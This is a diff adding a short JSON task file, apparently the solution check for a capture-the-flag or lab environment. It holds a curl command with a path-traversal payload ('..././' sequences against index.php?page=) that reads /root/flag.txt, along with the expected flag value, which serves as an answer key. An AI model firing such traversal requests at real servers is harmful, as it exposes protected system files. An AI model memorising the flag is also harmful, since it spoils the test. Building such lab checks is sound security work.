@@ -1,0 +1,13 @@
+{
+  "tasks": [
+    {
+      "id": "Wait env to start",
+      "command": "sleep 10"
+    },
+    {
+      "id": "Find Flag",
+      "command": "curl http://{ip}:80/index.php?page=..././..././..././root/flag.txt",
+      "expect": "bHN6WEm1IERIy8Oc"
+    }
+  ]
+}
